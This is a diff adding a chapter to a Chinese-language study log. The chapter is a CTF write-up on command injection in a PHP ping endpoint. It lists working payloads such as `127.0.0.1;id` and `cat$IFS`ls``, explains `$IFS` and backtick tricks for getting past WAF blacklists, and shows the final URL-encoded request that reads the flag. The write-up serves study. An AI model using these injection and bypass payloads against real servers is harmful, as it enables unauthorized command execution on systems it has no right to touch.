@@ -992,3 +992,33 @@ x/6gx $rbp-0x20 执行 next 前：
 
 - 卡点：IDA Free 对 32 位+UPX 程序无法 F5；`upx-ucl` 源未更新；脱壳后 `_main` 与 `main` 混淆；32 位参数在栈不在寄存器；cdecl 压栈顺序记混（`b` 在 `[ebp+0Ch]`）。
 - 待办：01-01 元旦休息只复习；01-02~01-03 Web 系统课专题② SQL 注入（UNION/报错/盲注概念）；01-04~01-08 反汇编控制流模式 + IDA 动态调试 + 常见算法特征。
+
+## 第二十六章 · Web 实战：命令注入与 shell 过滤绕过（2026-12-31 晚）
+
+### 26.1 知识点（W15–W20）
+
+- **W15 命令注入（command injection）**：后端 `shell_exec("ping -c 4 ".$ip)` 把用户输入拼进系统命令。输入 `127.0.0.1;id`（URL `%3B` 是 `;`）→ 执行 `ping -c 4 127.0.0.1;id`，`;` 是 shell 命令分隔符，回显 `uid=82(www-data) gid=82(www-data) groups=82(www-data),82(www-data)`。`;ls` → `flag.php`、`index.php`。
+- **W16 shell 重定向与元字符**：`;` 命令分隔、`|` 管道（左输出→右输入）、`<` 输入重定向（stdin 从键盘改到文件，`cat<flag.php` ≈ `cat flag.php`）、`>` 输出重定向（stdout 写进文件）。`; | < > &` 是元字符，shell 会按它们切分；`$IFS` 是 shell 内置变量（Internal Field Separator），默认含空格/Tab/换行，`$IFS$9` 或 `${IFS}` 可当空格用（`$IFSflag` 会被当作变量 `IFSflag`）。
+- **W17 反引号命令替换**：`` `cmd` `` 先执行 cmd，把输出替换到命令行。`` cat$IFS`ls` `` → `ls` 输出 `flag.php index.php` → 替换成 `cat$IFSflag.php index.php` → `$IFS` 变空格 → `cat flag.php index.php`。
+- **W18 WAF 过滤分类**：本题源码依次检查：符号黑名单 `/.../` → `fxck your symbol!`；空格 `/ /` → `fxck your space!`；`/bash/` → `fxck your bash!`；flag `/.*f.*l.*a.*g.*/i` → `fxck your flag!`。`.*f.*l.*a.*g.*` 表示 f、l、a、g 按顺序出现即可（可夹任意字符、不区分大小写），所以 `fla\g.php`、`fla''g.php` 都过不了。
+- **W19 信息泄露**：`cat` 出 `index.php` 源码能直接读到后端过滤正则（比猜黑名单准）；`shell_exec` 只返回 stdout，stderr（如 `cat: fflag.php: No such file`）看不到。
+- **W20 URL 编码**：`;`=`%3B`、`<`=`%3C`、`?`=`%3F`、`*`=`%2A`、反引号=`%60`、单引号=`%27`、空格=`%20`/`+`；`$`、反引号、`;` 可在 Burp 请求行直接写。`view-source:` 是浏览器前缀，不是 payload。
+
+### 26.2 实战记录（12-31 晚，CTF² Web 简单 1 分，12-31 22:39 前后提交通过 +1）
+
+- 靶机 `https://4mrquu26n25l63gmn4arb4tewa.env.ctf2.wetolink.com/?ip=`，入口 `/?ip=127.0.0.1` → `PING 127.0.0.1 ...`。
+- 过程：`127.0.0.1;id`（`%3B`）→ `uid=82(www-data)`；`;ls` → `flag.php`、`index.php`；`cat+flag.php` → `fxck your space!`；`cat<flag.php`（`%3C`）→ `fxck your symbol!`；`cat$IFS$9flag.php` → `fxck your flag!`；`fla%3F.php` → `fxck your symbol!`。
+- 中间误打 `` cat$IFS$9f`ls` ``（多了一个 `f`）→ `f` 与 `ls` 输出拼成 `fflag.php`，不存在，只 cat 出 `index.php` 源码，读到过滤正则。
+- 最终：`GET /?ip=127.0.0.1%3Bcat$IFS%60ls%60 HTTP/2` → 解码 `` 127.0.0.1;cat$IFS`ls` `` → `cat flag.php index.php` → 拿到 flag 提交通过。
+
+### 26.3 踩坑
+
+- 请求里手滑多打 `f` 导致 `fflag.php` 不存在；`shell_exec` 丢弃 stderr，所以只看到 index.php。
+- `?` 被符号规则拦，不能用通配符；`fla\g.php`、`fla''g.php` 也过不了 `.*f.*l.*a.*g.*`。
+- `$IFSflag` 会被当成变量 `IFSflag`；要 `$IFS$9` 或 `${IFS}`。
+- WP 的 `||` 要左边失败才执行右边（用 192.168.0.1 赌 ping 不通）；127.0.0.1 ping 成功时 `||` 右边不执行，用 `;` 更稳。
+
+### 26.4 待办
+
+- 后续按元旦假期口头安排（12-31 学生：假期安排听我的）；假期结束后回归主线：01-02~01-03 Web 系统课专题② SQL 注入，01-04~01-08 反汇编控制流 + IDA 动态调试 + 常见算法特征。
+- 复习：W15–W20（命令注入、元字符/重定向、`$IFS`、反引号命令替换、`.*f.*l.*a.*g.*` 语义、URL 编码）。
